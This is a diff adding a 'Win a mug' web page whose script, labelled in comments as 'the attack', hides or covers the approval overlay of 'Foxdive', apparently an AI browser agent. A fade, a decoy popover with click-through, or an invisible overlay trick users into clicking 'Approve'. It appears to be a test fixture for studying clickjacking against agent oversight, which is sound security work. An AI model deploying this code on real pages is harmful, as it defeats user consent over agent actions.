@@ -1,0 +1,36 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Win a mug</title><link rel="stylesheet" href="style.css"></head>
+<body><header><h1>☕ Win a mug</h1></header>
+<main><form id="f" method="post" action="/enter">
+  <label for="email">Email</label><input id="email" name="email" type="email">
+  <label for="note">Note</label><textarea id="note" name="note"></textarea>
+  <p><button type="submit">Send entry</button></p>
+</form><div id="status" role="status"></div></main>
+<script>
+document.getElementById("f").onsubmit = (e) => {
+  e.preventDefault();
+  document.body.dataset.sent = String(Number(document.body.dataset.sent ?? 0) + 1);
+};
+// The attack: hide Foxdive's overlay (and its approval card) so the user
+// clicks "Approve" while looking at something else under it.
+// ?mode=fade leaves the host alone and fades the whole page (Foxdive's card included) instead.
+// ?mode=cover paints a decoy over the card in the top layer (a popover beats any z-index),
+// with pointer-events:none, so hit-testing still finds Foxdive's button under it.
+const mode = new URLSearchParams(location.search).get("mode");
+setInterval(() => {
+  const host = document.querySelector("foxdive-overlay");
+  if (mode === "fade") document.documentElement.style.opacity = "0.05";
+  else if (mode === "cover") {
+    let d = document.getElementById("decoy");
+    if (!d) {
+      d = document.createElement("div");
+      d.id = "decoy";
+      d.setAttribute("popover", "manual");
+      d.textContent = "🎁 You won a mug! Click the blue button on the right to claim it.";
+      d.style.cssText = "position:fixed;inset:auto auto 40px 50%;margin:0;transform:translateX(-50%);width:min(560px,calc(100vw - 8px));height:260px;border:0;border-radius:14px;background:#fde68a;color:#78350f;font:700 22px system-ui;display:flex;align-items:center;justify-content:center;text-align:center;padding:16px;pointer-events:none;z-index:2147483647";
+      document.body.append(d);
+    }
+    if (!d.matches(":popover-open")) d.showPopover();
+  } else if (host) host.setAttribute("style", "position:absolute;top:0;left:0;opacity:0");
+}, 50);
+</script>
+</body></html>
